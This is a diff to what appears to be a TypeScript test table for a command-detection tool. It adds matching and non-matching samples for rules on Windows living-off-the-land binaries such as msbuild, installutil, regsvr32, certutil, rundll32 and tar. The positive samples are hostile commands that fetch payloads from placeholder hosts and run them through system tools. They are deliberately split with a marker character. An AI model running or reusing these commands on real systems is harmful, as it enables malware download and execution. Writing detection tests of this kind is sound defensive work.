@@ -85,6 +85,15 @@ export const RULE_CASES: Record<string, RuleCase> = {
     neg: [`${PS} -c Get-Date`, 'set PATH=%PATH%;C:\\tools & echo %PATH%', "$name = 'World'; Write-Host \"Hello $name\"", "('a','b','c') -join ','", 'set NODE_ENV=production&& npm run build'],
   },
   'cmd.lolbin.mshta': { pos: [arm('msh¦ta https://example.test/a.hta')], neg: ['regsvr32 /s mshtml.dll'] },
+  'cmd.lolbin.msbuild': {
+    pos: [arm('ms¦build.exe %TEMP%\\b.proj'), arm('iwr https://example.test/b.xml -OutFile b.xml; & $m b.xml # ms¦build')],
+    neg: ['msbuild MySolution.sln /p:Configuration=Release', 'dotnet msbuild src/App.csproj -t:Build'],
+  },
+  'cmd.lolbin.dotnet-tools': { pos: [arm('C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\install¦util.exe /logfile= /U %TEMP%\\a.dll')], neg: ['installutil MyService.exe'] },
+  'cmd.win.tar-masquerade': {
+    pos: [arm('cu¦rl -o %TEMP%\\invoice.pdf https://example.test/i && tar -xf %TEMP%\\invoice.pdf -C %TEMP%'), 'tar xvf report.pdf'],
+    neg: ['tar -czf backup.tar.gz docs/', 'tar -xzf node-v22.tar.gz', 'tar -cf notes.txt.tar notes.txt', 'tar -xf backup.tar notes.txt'],
+  },
   'cmd.lolbin.rundll32': { pos: [arm('rundll32.exe java¦script:"\\..\\mshtml,RunHTMLApplication"')], neg: ['rundll32 shell32.dll,Control_RunDLL desk.cpl'] },
   'cmd.lolbin.regsvr32': { pos: [arm('regsvr32 /s /n /u /i:https://example.test/f.sct scr¦obj.dll')], neg: ['regsvr32 /s mylib.dll'] },
   'cmd.lolbin.certutil': { pos: [arm('certutil -url¦cache -split -f https://example.test/a.exe a.exe')], neg: ['certutil -hashfile file.iso SHA256'] },
